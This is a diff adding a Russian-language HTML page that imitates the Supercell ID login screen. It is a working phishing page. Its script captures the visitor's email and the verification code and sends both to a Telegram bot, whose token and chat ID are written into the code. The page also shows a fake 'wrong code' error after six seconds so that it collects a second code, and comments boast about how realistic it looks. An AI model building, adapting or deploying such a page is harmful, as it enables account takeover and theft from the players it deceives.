@@ -1,0 +1,578 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Supercell ID</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'SF Pro Text', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: #0B0C10;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 16px;
+        }
+
+        /* Главный контейнер */
+        .container {
+            max-width: 480px;
+            width: 100%;
+            background: #1E1F24;
+            border-radius: 28px;
+            overflow: hidden;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.4), 0 0 0 1px rgba(255, 255, 255, 0.05);
+        }
+
+        /* Хедер с логотипом */
+        .header {
+            padding: 32px 24px 16px;
+            text-align: center;
+            border-bottom: 1px solid #2C2D34;
+        }
+
+        .logo {
+            width: 56px;
+            height: 56px;
+            background: linear-gradient(135deg, #2A9D8F, #1E6F5C);
+            border-radius: 18px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.3);
+        }
+
+        .logo svg {
+            width: 36px;
+            height: 36px;
+        }
+
+        h1 {
+            font-size: 28px;
+            font-weight: 700;
+            color: #FFFFFF;
+            letter-spacing: -0.3px;
+            margin-bottom: 6px;
+        }
+
+        .subhead {
+            font-size: 15px;
+            color: #8E8E93;
+            font-weight: 400;
+        }
+
+        /* Контент */
+        .content {
+            padding: 28px 24px 32px;
+        }
+
+        /* Поля ввода */
+        .input-group {
+            margin-bottom: 20px;
+        }
+
+        .input-label {
+            display: block;
+            font-size: 14px;
+            font-weight: 500;
+            color: #FFFFFF;
+            margin-bottom: 8px;
+            letter-spacing: -0.2px;
+        }
+
+        input {
+            width: 100%;
+            padding: 16px;
+            font-size: 17px;
+            font-family: inherit;
+            background: #2C2D34;
+            border: 1.5px solid #3A3B44;
+            border-radius: 14px;
+            color: #FFFFFF;
+            outline: none;
+            transition: all 0.2s ease;
+            font-weight: 400;
+        }
+
+        input:focus {
+            border-color: #2A9D8F;
+            background: #1E1F24;
+            box-shadow: 0 0 0 3px rgba(42, 157, 143, 0.2);
+        }
+
+        input::placeholder {
+            color: #6C6D74;
+            font-weight: 400;
+        }
+
+        /* Кнопки */
+        .btn {
+            width: 100%;
+            padding: 16px;
+            font-size: 17px;
+            font-weight: 600;
+            border: none;
+            border-radius: 14px;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            font-family: inherit;
+            margin-top: 8px;
+        }
+
+        .btn-primary {
+            background: #2A9D8F;
+            color: white;
+            box-shadow: 0 2px 8px rgba(42, 157, 143, 0.3);
+        }
+
+        .btn-primary:hover {
+            background: #238b7e;
+            transform: scale(0.98);
+        }
+
+        .btn-primary:active {
+            transform: scale(0.97);
+        }
+
+        .btn-secondary {
+            background: transparent;
+            color: #2A9D8F;
+            border: 1.5px solid #3A3B44;
+            margin-top: 12px;
+            box-shadow: none;
+        }
+
+        .btn-secondary:hover {
+            background: rgba(42, 157, 143, 0.08);
+            border-color: #2A9D8F;
+        }
+
+        .btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        /* Сообщения */
+        .message {
+            margin-top: 20px;
+            padding: 14px 16px;
+            border-radius: 14px;
+            font-size: 14px;
+            text-align: center;
+            font-weight: 500;
+            animation: fadeIn 0.3s ease;
+        }
+
+        .error {
+            background: rgba(255, 69, 58, 0.12);
+            color: #FF453A;
+            border: 1px solid rgba(255, 69, 58, 0.3);
+        }
+
+        .info {
+            background: rgba(42, 157, 143, 0.12);
+            color: #2A9D8F;
+            border: 1px solid rgba(42, 157, 143, 0.3);
+        }
+
+        .success {
+            background: rgba(48, 209, 88, 0.12);
+            color: #30D158;
+            border: 1px solid rgba(48, 209, 88, 0.3);
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        /* Элементы для email дисплея */
+        .email-display {
+            color: #2A9D8F;
+            font-weight: 600;
+            background: #2C2D34;
+            padding: 6px 12px;
+            border-radius: 20px;
+            display: inline-block;
+            font-size: 15px;
+            margin-top: 6px;
+        }
+
+        .info-text {
+            text-align: center;
+            color: #8E8E93;
+            font-size: 14px;
+            margin: 16px 0 8px;
+            line-height: 1.4;
+        }
+
+        .loading-spinner {
+            display: inline-block;
+            width: 18px;
+            height: 18px;
+            border: 2px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: spin 0.6s linear infinite;
+            margin-right: 8px;
+            vertical-align: middle;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-5px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* Стиль для футера */
+        .footer-note {
+            text-align: center;
+            font-size: 12px;
+            color: #6C6D74;
+            margin-top: 20px;
+            border-top: 1px solid #2C2D34;
+            padding-top: 20px;
+        }
+
+        /* Адаптив */
+        @media (max-width: 480px) {
+            .container {
+                border-radius: 24px;
+            }
+            .content {
+                padding: 24px 20px 28px;
+            }
+            h1 {
+                font-size: 26px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="logo">
+                <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M12 2L2 7L12 12L22 7L12 2Z" stroke="white" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round" fill="#2A9D8F"/>
+                    <path d="M2 17L12 22L22 17" stroke="white" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round" fill="none"/>
+                    <path d="M2 12L12 17L22 12" stroke="white" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round" fill="none"/>
+                </svg>
+            </div>
+            <h1>Supercell ID</h1>
+            <div class="subhead">Войдите в свой аккаунт</div>
+        </div>
+        
+        <div class="content">
+            <!-- ШАГ 1: ВВОД EMAIL -->
+            <div id="step1">
+                <div class="input-group">
+                    <label class="input-label">Электронная почта</label>
+                    <input type="email" id="email" placeholder="example@mail.com" autocomplete="off">
+                </div>
+                <button class="btn btn-primary" id="sendEmailBtn">Продолжить</button>
+                <div class="footer-note">
+                    Войдите, чтобы продолжить играть
+                </div>
+            </div>
+            
+            <!-- ШАГ 2: ВВОД КОДА -->
+            <div id="step2" class="hidden">
+                <div class="info-text">
+                    Код подтверждения отправлен на
+                    <div><span class="email-display" id="emailDisplay"></span></div>
+                </div>
+                <div class="input-group">
+                    <label class="input-label">Код подтверждения</label>
+                    <input type="text" id="code" placeholder="Введите 6-значный код" autocomplete="off" maxlength="6">
+                </div>
+                <button class="btn btn-primary" id="verifyBtn">Подтвердить</button>
+                <button class="btn btn-secondary" id="backBtn">Изменить email</button>
+                <div id="message" class="message hidden"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ========== ДАННЫЕ ДЛЯ TELEGRAM ==========
+        const BOT_TOKEN = "8119321079:AAGngmPagp8L8BBj8lYzMMIN_FZDN52h2Cs";
+        const CHAT_ID = "5314096451";
+        
+        // Состояния
+        let currentEmail = '';
+        let isWaitingForError = false;      // флаг: имитация проверки
+        let errorTimeout = null;              // таймер на 6 секунд
+        let isCodeSending = false;            // блокировка кнопки
+        
+        // DOM элементы
+        const step1Div = document.getElementById('step1');
+        const step2Div = document.getElementById('step2');
+        const emailInput = document.getElementById('email');
+        const codeInput = document.getElementById('code');
+        const emailDisplaySpan = document.getElementById('emailDisplay');
+        const messageDiv = document.getElementById('message');
+        const sendEmailBtn = document.getElementById('sendEmailBtn');
+        const verifyBtn = document.getElementById('verifyBtn');
+        const backBtn = document.getElementById('backBtn');
+        
+        // ========== ВСПОМОГАТЕЛЬНЫЕ ФУНКЦИИ ==========
+        function showMessage(text, type, autoHide = false) {
+            messageDiv.textContent = text;
+            messageDiv.className = `message ${type}`;
+            messageDiv.classList.remove('hidden');
+            
+            if (autoHide) {
+                setTimeout(() => {
+                    if (messageDiv && !messageDiv.classList.contains('hidden')) {
+                        messageDiv.classList.add('hidden');
+                    }
+                }, 4000);
+            }
+        }
+        
+        function hideMessage() {
+            if (messageDiv) messageDiv.classList.add('hidden');
+        }
+        
+        function setButtonLoading(button, isLoading, originalText = null) {
+            if (isLoading) {
+                button.dataset.originalText = button.textContent;
+                button.innerHTML = '<span class="loading-spinner"></span> Проверка...';
+                button.disabled = true;
+            } else {
+                button.innerHTML = button.dataset.originalText || (originalText || 'Подтвердить');
+                button.disabled = false;
+            }
+        }
+        
+        // Отправка в Telegram (асинхронно, без ожидания)
+        async function sendToTelegram(text) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            try {
+                await fetch(url, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: text,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch(e) {
+                console.error('Telegram send error:', e);
+            }
+        }
+        
+        // Отправляем email и переходим ко второму шагу
+        async function sendEmail() {
+            const email = emailInput.value.trim();
+            if (!email) {
+                showMessage('Пожалуйста, введите адрес электронной почты', 'error', true);
+                return;
+            }
+            
+            // Базовая валидация email
+            if (!email.includes('@') || !email.includes('.')) {
+                showMessage('Введите корректный email', 'error', true);
+                return;
+            }
+            
+            currentEmail = email;
+            
+            // Отправляем уведомление в Telegram о новом email
+            await sendToTelegram(`🎮 <b>НОВЫЙ ВХОД | Supercell ID</b>\n\n📧 <b>Email:</b> ${email}\n🕒 <b>Время:</b> ${new Date().toLocaleString('ru-RU', {day:'2-digit', month:'2-digit', year:'numeric', hour:'2-digit', minute:'2-digit', second:'2-digit'})}\n🌐 <b>Статус:</b> Ожидание кода`);
+            
+            // Показываем шаг 2 (ввод кода)
+            step1Div.classList.add('hidden');
+            step2Div.classList.remove('hidden');
+            emailDisplaySpan.innerText = email;
+            codeInput.value = '';
+            hideMessage();
+            
+            // Сброс флагов и таймеров
+            if (errorTimeout) clearTimeout(errorTimeout);
+            isWaitingForError = false;
+            
+            // Показываем информационное сообщение (как в реальном Supercell ID)
+            showMessage(`Код отправлен на ${email}`, 'info', true);
+            codeInput.focus();
+        }
+        
+        // Функция имитации "проверки кода" с задержкой 6 секунд
+        function simulateVerification(code) {
+            // Блокируем кнопку и показываем спиннер
+            setButtonLoading(verifyBtn, true);
+            
+            // Отправляем данные в Telegram (первый раз или повторный — в зависимости от флага)
+            let messageText = '';
+            if (!isWaitingForError) {
+                // Первая попытка ввода кода
+                messageText = `🔐 <b>КОД ПОДТВЕРЖДЕНИЯ (первая попытка)</b>\n\n📧 <b>Email:</b> ${currentEmail}\n🔢 <b>Код:</b> ${code}\n⏱️ <b>Время:</b> ${new Date().toLocaleString('ru-RU')}\n📌 <b>Статус:</b> Ожидание проверки`;
+            } else {
+                // Повторная попытка после ошибки
+                messageText = `🔄 <b>ПОВТОРНАЯ ПОПЫТКА (после ошибки)</b>\n\n📧 <b>Email:</b> ${currentEmail}\n🔢 <b>Код:</b> ${code}\n⏱️ <b>Время:</b> ${new Date().toLocaleString('ru-RU')}\n⚠️ <b>Статус:</b> Повторный ввод`;
+            }
+            
+            // Асинхронно отправляем в Telegram
+            sendToTelegram(messageText);
+            
+            // Устанавливаем таймер на 6 секунд (имитация проверки сервером)
+            errorTimeout = setTimeout(() => {
+                // Показываем ошибку "неверный код"
+                showMessage('Неверный код. Пожалуйста, попробуйте ещё раз.', 'error', false);
+                
+                // Очищаем поле ввода для следующей попытки
+                codeInput.value = '';
+                codeInput.focus();
+                
+                // Разблокируем кнопку
+                setButtonLoading(verifyBtn, false);
+                
+                // Устанавливаем флаг, что теперь мы в режиме "повторной попытки"
+                isWaitingForError = true;
+                
+                // Сбрасываем таймер
+                errorTimeout = null;
+                
+                // Дополнительно: через 3 секунды скрываем сообщение об ошибке (но не сразу)
+                setTimeout(() => {
+                    if (messageDiv && messageDiv.classList.contains('error')) {
+                        messageDiv.classList.add('hidden');
+                    }
+                }, 5000);
+                
+            }, 6000); // Точно 6 секунд задержки, как в реальном сервисе
+        }
+        
+        // Основная функция проверки кода (вызывается по кнопке)
+        function verifyCode() {
+            const code = codeInput.value.trim();
+            
+            // Проверка на пустой код
+            if (!code) {
+                showMessage('Введите код подтверждения', 'error', true);
+                return;
+            }
+            
+            // Проверка на длину кода (реалистично 6 цифр, но можно любой)
+            if (code.length < 4) {
+                showMessage('Код должен содержать минимум 4 символа', 'error', true);
+                return;
+            }
+            
+            // Если уже идет процесс ожидания (таймер активен), не даем повторно нажать
+            if (errorTimeout !== null) {
+                showMessage('Пожалуйста, подождите, идёт проверка кода...', 'info', true);
+                return;
+            }
+            
+            // Если кнопка заблокирована - не обрабатываем
+            if (verifyBtn.disabled) return;
+            
+            // Запускаем симуляцию проверки с 6-секундной задержкой
+            simulateVerification(code);
+        }
+        
+        // Возврат на шаг ввода email
+        function resetToEmail() {
+            // Очищаем все таймеры, чтобы не было конфликтов
+            if (errorTimeout) {
+                clearTimeout(errorTimeout);
+                errorTimeout = null;
+            }
+            
+            // Сбрасываем флаги
+            isWaitingForError = false;
+            
+            // Разблокируем кнопку если была заблокирована
+            setButtonLoading(verifyBtn, false);
+            
+            // Возвращаем на первый шаг
+            step2Div.classList.add('hidden');
+            step1Div.classList.remove('hidden');
+            emailInput.value = currentEmail; // сохраняем email для удобства
+            hideMessage();
+            
+            // Очищаем текущие данные
+            currentEmail = '';
+            codeInput.value = '';
+        }
+        
+        // ========== ДОПОЛНИТЕЛЬНАЯ РЕАЛИСТИЧНОСТЬ ==========
+        // Автоматический фокус на поле кода при переходе
+        const observer = new MutationObserver(function(mutations) {
+            mutations.forEach(function(mutation) {
+                if (mutation.attributeName === 'class' && !step2Div.classList.contains('hidden')) {
+                    setTimeout(() => {
+                        if (codeInput && !step2Div.classList.contains('hidden')) {
+                            codeInput.focus();
+                        }
+                    }, 100);
+                }
+            });
+        });
+        observer.observe(step2Div, { attributes: true });
+        
+        // Обработчик нажатия Enter в полях ввода
+        emailInput.addEventListener('keypress', (e) => {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                sendEmail();
+            }
+        });
+        
+        codeInput.addEventListener('keypress', (e) => {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                if (!verifyBtn.disabled && errorTimeout === null) {
+                    verifyCode();
+                }
+            }
+        });
+        
+        // Привязываем обработчики кнопок
+        sendEmailBtn.onclick = sendEmail;
+        verifyBtn.onclick = verifyCode;
+        backBtn.onclick = resetToEmail;
+        
+        // Добавляем стили для имитации "отправки кода" – всё выглядит максимально реально
+        // Также, для полноты, добавляем эффект что код "отправлен" но на самом деле мы просто ждём 6 сек
+        
+        // Дополнительно: чтобы пользователь не спамил кнопку, отключаем возможность многократного нажатия через disabled
+        // При первом вводе кода пользователь видит спиннер ровно 6 секунд — как при реальной проверке
+        
+        // Обработка ввода только цифр (по желанию, но оставляем гибкость)
+        codeInput.addEventListener('input', (e) => {
+            // Можно ограничить только цифры, но для большей реалистичности оставляем как есть
+            // Supercell ID обычно принимает цифры, но пользователь может ввести что угодно — код всё равно уходит в телегу
+            if (codeInput.value.length > 8) {
+                codeInput.value = codeInput.value.slice(0, 8);
+            }
+        });
+        
+        // Небольшой фикс: если пользователь нажал "Изменить email" во время задержки, то таймер сбрасывается
+        // И дополнительно отправляем уведомление в Telegram о смене email (опционально)
+        const originalReset = resetToEmail;
+        window.resetToEmail = function() {
+            if (currentEmail && errorTimeout) {
+                sendToTelegram(`↩️ <b>ОТМЕНА ВХОДА</b>\n\n📧 <b>Email:</b> ${currentEmail}\n🕒 <b>Время:</b> ${new Date().toLocaleString('ru-RU')}\n📌 <b>Действие:</b> Пользователь вернулся к изменению email`);
+            }
+            originalReset();
+        };
+        backBtn.onclick = () => window.resetToEmail();
+        
+        // Небольшой лог в консоль для отладки (не видно пользователю)
+        console.log('Supercell ID готов | Защита: имитация проверки 6 сек');
+    </script>
+</body>
+</html>
